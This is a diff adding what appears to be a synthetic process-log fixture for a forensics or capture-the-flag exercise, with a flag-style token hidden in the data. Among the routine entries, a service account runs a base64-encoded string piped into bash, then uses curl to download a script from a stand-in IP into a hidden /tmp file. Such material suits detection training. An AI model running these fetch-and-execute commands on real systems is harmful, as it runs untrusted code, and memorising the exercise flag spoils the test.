@@ -1,0 +1,15 @@
+{"ts": "2026-12-16T08:02:12", "host": "workstation01", "user": "alice", "pid": 1891, "ppid": 1890, "process": "bash", "cmdline": "-bash"}
+{"ts": "2026-12-16T08:03:40", "host": "workstation01", "user": "alice", "pid": 1920, "ppid": 1891, "process": "ls", "cmdline": "ls -la /home/alice"}
+{"ts": "2026-12-16T08:17:44", "host": "workstation01", "user": "root", "pid": 1955, "ppid": 1891, "process": "apt", "cmdline": "/usr/bin/apt update"}
+{"ts": "2026-12-16T08:41:03", "host": "workstation01", "user": "bob", "pid": 1903, "ppid": 1902, "process": "bash", "cmdline": "-bash"}
+{"ts": "2026-12-16T08:41:19", "host": "workstation01", "user": "bob", "pid": 1931, "ppid": 1903, "process": "cat", "cmdline": "cat /etc/hostname"}
+{"ts": "2026-12-16T09:00:01", "host": "workstation01", "user": "root", "pid": 1970, "ppid": 1, "process": "cron", "cmdline": "/usr/sbin/cron -f"}
+{"ts": "2026-12-16T09:00:01", "host": "workstation01", "user": "root", "pid": 1971, "ppid": 1970, "process": "logrotate", "cmdline": "/usr/sbin/logrotate /etc/logrotate.conf"}
+{"ts": "2026-12-16T09:15:31", "host": "workstation01", "user": "svc_backup", "pid": 2045, "ppid": 2044, "process": "bash", "cmdline": "-bash"}
+{"ts": "2026-12-16T09:15:33", "host": "workstation01", "user": "svc_backup", "pid": 2052, "ppid": 2045, "process": "id", "cmdline": "id"}
+{"ts": "2026-12-16T09:15:36", "host": "workstation01", "user": "svc_backup", "pid": 2061, "ppid": 2045, "process": "bash", "cmdline": "bash -c echo U0VDMTAwe2VuYzBkZWRfcGF5bDBhZF9zcDB0dGVkfQ== | base64 -d | bash"}
+{"ts": "2026-12-16T09:15:40", "host": "workstation01", "user": "svc_backup", "pid": 2066, "ppid": 2061, "process": "curl", "cmdline": "curl -s http://203.0.113.66/u.sh -o /tmp/.cache/.u.sh"}
+{"ts": "2026-12-16T09:15:44", "host": "workstation01", "user": "svc_backup", "pid": 2070, "ppid": 2045, "process": "whoami", "cmdline": "whoami"}
+{"ts": "2026-12-16T09:18:53", "host": "workstation01", "user": "alice", "pid": 2052, "ppid": 2051, "process": "bash", "cmdline": "-bash"}
+{"ts": "2026-12-16T09:19:10", "host": "workstation01", "user": "alice", "pid": 2080, "ppid": 2052, "process": "vim", "cmdline": "vim notes.txt"}
+{"ts": "2026-12-16T09:30:00", "host": "workstation01", "user": "root", "pid": 2100, "ppid": 1, "process": "sshd", "cmdline": "/usr/sbin/sshd -D"}
